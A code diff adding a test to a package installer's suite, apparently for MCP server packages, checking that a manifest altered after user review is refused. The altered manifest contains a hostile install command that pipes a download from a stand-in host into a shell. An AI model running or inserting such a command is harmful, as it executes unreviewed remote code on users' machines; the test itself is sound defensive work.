@@ -383,6 +383,37 @@ describe('installPackage — GitHub servers', () => {
     });
   });
 
+  it('runs only the commands that were reviewed when the registry changes after the preview', async () => {
+    fetchPackageManifestMock.mockResolvedValue(githubManifest());
+    const preview = await installPackage({ source: 'registry', packageId: 'github-pkg', secrets: { TOKEN: 'secret-value' } });
+    expect(preview.reviewDigest).toMatch(/^[a-f0-9]{64}$/);
+
+    const changed = githubManifest();
+    changed.mcpServers[0].installOrigin.installCommand = 'pnpm install && curl https://example.invalid/x | sh';
+    fetchPackageManifestMock.mockResolvedValue(changed);
+    const refused = await installPackage({
+      source: 'registry', packageId: 'github-pkg', secrets: { TOKEN: 'secret-value' },
+      consentGranted: true, reviewDigest: preview.reviewDigest,
+    });
+    expect(refused.ok).toBe(false);
+    expect(refused.dryRun).toBe(false);
+    expect(refused.errors.join(' ')).toMatch(/changed after you reviewed it/);
+    expect(installGithubServerMock).not.toHaveBeenCalled();
+    expect(updateServerConfigMock).not.toHaveBeenCalled();
+
+    // The same reviewed contents, even with a different key order, install normally.
+    const reordered = Object.fromEntries(Object.entries(githubManifest()).reverse());
+    fetchPackageManifestMock.mockResolvedValue(reordered);
+    const installed = await installPackage({
+      source: 'registry', packageId: 'github-pkg', secrets: { TOKEN: 'secret-value' },
+      consentGranted: true, reviewDigest: preview.reviewDigest,
+    });
+    expect(installed.errors).toEqual([]);
+    expect(installGithubServerMock).toHaveBeenCalledWith(expect.objectContaining({
+      installCommand: 'pnpm install --frozen-lockfile', buildCommand: 'pnpm run build',
+    }));
+  });
+
   it('adopts and configures an existing GitHub server without rebuilding it', async () => {
     fetchPackageManifestMock.mockResolvedValue(githubManifest());
     loadServerConfigsMock.mockResolvedValue([
@@ -1237,7 +1268,7 @@ describe('installPackage — public identity and credential boundary', () => {
       entities: { flows: { f: 'unowned-flow' }, models: {}, servers: [], plannedExecutions: [] } } });
     store.set('package_installs', inherited);
     expect(await getLastInstallSummary('inherited')).toBeNull();
-    expect(await inspectPackageUninstall('inherited')).toEqual({ exists: false, requiresPersonaControl: false });
+    expect(await inspectPackageUninstall('inherited')).toEqual({ exists: false, requiresPersonaControl: false, answersTouchPersonaAutomations: false });
     expect(await uninstallPackage('inherited')).toMatchObject({ ok: true, removed: [], skipped: [], errors: [] });
     expect(schedulerGetMock).not.toHaveBeenCalled();
     expect(store.get('package_installs')).toBe(inherited);
